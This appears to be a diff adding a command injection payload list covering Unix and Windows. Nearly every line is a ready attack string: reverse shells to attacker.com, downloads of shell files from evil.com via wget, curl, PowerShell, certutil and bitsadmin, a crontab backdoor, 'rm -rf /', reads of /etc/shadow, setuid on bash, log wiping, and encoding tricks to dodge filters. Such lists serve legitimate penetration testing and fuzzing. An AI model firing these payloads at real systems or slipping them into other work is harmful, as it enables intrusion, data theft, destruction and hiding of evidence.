@@ -1,0 +1,126 @@
+# Command Injection Payloads Collection
+# =====================================
+# Comprehensive list of OS command injection vectors
+
+# Unix/Linux Commands
+
+# Semicolon Injection
+;ls
+;ls -la
+;cat /etc/passwd
+;whoami
+;id
+;pwd
+;uname -a
+;ls /
+
+# Pipe Injection
+|ls
+|cat /etc/passwd
+|whoami
+|bash -i
+|sh -i
+
+# Backtick Injection
+`ls`
+`cat /etc/passwd`
+`whoami`
+`id`
+
+# $() Substitution
+$(ls)
+$(cat /etc/passwd)
+$(whoami)
+${IFS}cat${IFS}/etc/passwd
+
+# Double Commands
+ls;ls
+whoami;id
+cat /etc/passwd;ls
+
+# Chained Commands
+ls -l /etc && whoami
+cat /etc/passwd || echo "failed"
+id | tee /tmp/out.txt
+
+# File Operations
+;rm -rf /
+;rm -rf /var/www/*
+;chmod 777 /etc/passwd
+;mv /bin/sh /bin/bash
+
+# Network Commands
+;wget http://evil.com/shell.sh
+;curl http://evil.com/shell.sh -o /tmp/sh
+;nc -e /bin/bash attacker.com 4444
+;bash -i >& /dev/tcp/attacker.com/4444 0>&1
+
+# Information Gathering
+;id
+;whoami
+;cat /etc/passwd
+;cat /etc/shadow
+;cat /etc/hosts
+;hostname
+;uname -a
+;cat /proc/version
+;cat /proc/mounts
+;cat /etc/resolv.conf
+
+# Privilege Escalation Patterns
+;sudo su -
+;su -
+;chmod +s /bin/bash
+
+# Cron Jobs
+;echo "* * * * * root nc -e /bin/bash attacker.com 4444" >> /etc/crontab
+
+# Log Deletion
+;rm -f /var/log/*.log
+;echo "" > /var/log/auth.log
+
+# Windows Commands (for RCE)
+
+# Semicolon
+;dir
+;type C:\\Windows\\win.ini
+;ipconfig
+;whoami
+;net user
+
+# Pipe
+|dir
+|type C:\\Windows\\win.ini
+|whoami
+
+# Command Separators
+&dir
+&whoami
+&&dir
+||dir
+
+# Common Windows Payloads
+;powershell -c "Invoke-WebRequest -Uri 'http://evil.com/shell.exe' -OutFile 'C:\\temp\\shell.exe'"
+;certutil -urlcache -split -f http://evil.com/shell.exe C:\\temp\\shell.exe
+;bitsadmin /transfer job http://evil.com/shell.exe C:\\temp\\shell.exe
+
+# Encoding Variations
+%3Bwhoami
+%7Cid
+%24%28whoami%29
+%60whoami%60
+
+# Null Byte Injection
+;ls%00
+;cat /etc/passwd%00
+
+# Newline Injection
+\nls
+%0als
+\r\nwhoami
+
+# Whitespace Variations
+;ls${IFS}
+;cat${IFS}/etc/passwd
+;cat%09/etc/passwd
+;cat%0a/etc/passwd
